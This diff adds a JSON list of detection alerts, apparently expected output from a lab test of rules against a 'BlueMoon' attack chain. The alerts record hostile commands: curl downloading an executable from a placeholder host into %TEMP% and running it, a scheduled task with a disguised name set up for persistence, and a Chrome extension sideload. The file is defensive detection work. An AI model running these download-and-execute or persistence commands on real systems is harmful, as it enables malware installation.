@@ -1,0 +1,54 @@
+[
+  {
+    "rule": "BM-01",
+    "severity": "high",
+    "reason": "browser spawned a shell/LOLBin",
+    "host": "LAB-WIN10-01",
+    "time": "2026-09-01 10:00:00.000",
+    "image": "C:\\Windows\\System32\\cmd.exe",
+    "commandline": "cmd.exe /c curl -f -sS -o \"%TEMP%\\msgbox.exe\" https://example.invalid/x && \"%TEMP%\\msgbox.exe\""
+  },
+  {
+    "rule": "BM-02",
+    "severity": "high",
+    "reason": "curl downloads an executable into %TEMP%",
+    "host": "LAB-WIN10-01",
+    "time": "2026-09-01 10:00:01.000",
+    "image": "C:\\Windows\\System32\\curl.exe",
+    "commandline": "curl -f -sS -o \"C:\\Users\\labuser\\AppData\\Local\\Temp\\msgbox.exe\" https://example.invalid/x"
+  },
+  {
+    "rule": "BM-03",
+    "severity": "high",
+    "reason": "scheduled task name from BlueMoon reporting",
+    "host": "LAB-WIN10-01",
+    "time": "2026-09-01 10:00:05.000",
+    "image": "C:\\Windows\\System32\\schtasks.exe",
+    "commandline": "schtasks /create /tn \"Windows Scheduled System\" /sc minute /mo 5 /tr C:\\Users\\labuser\\AppData\\Local\\x.exe"
+  },
+  {
+    "rule": "BM-05",
+    "severity": "high",
+    "reason": "DNS query to published BlueMoon infrastructure",
+    "host": "LAB-WIN10-01",
+    "time": "2026-09-01 10:00:06.000",
+    "image": "C:\\Users\\labuser\\AppData\\Local\\Temp\\msgbox.exe",
+    "commandline": null
+  },
+  {
+    "rule": "BM-04",
+    "severity": "medium",
+    "reason": "non-browser process wrote Chrome Secure Preferences (extension sideload)",
+    "host": "LAB-WIN10-01",
+    "time": "2026-09-01 10:00:07.000",
+    "image": "C:\\Users\\labuser\\AppData\\Local\\Temp\\msgbox.exe",
+    "commandline": null
+  },
+  {
+    "rule": "BM-CHAIN",
+    "severity": "critical",
+    "host": "LAB-WIN10-01",
+    "time": "2026-09-01 10:00:00.000",
+    "reason": "browser->shell->curl TEMP exe sequence (matches published BlueMoon tree)"
+  }
+]
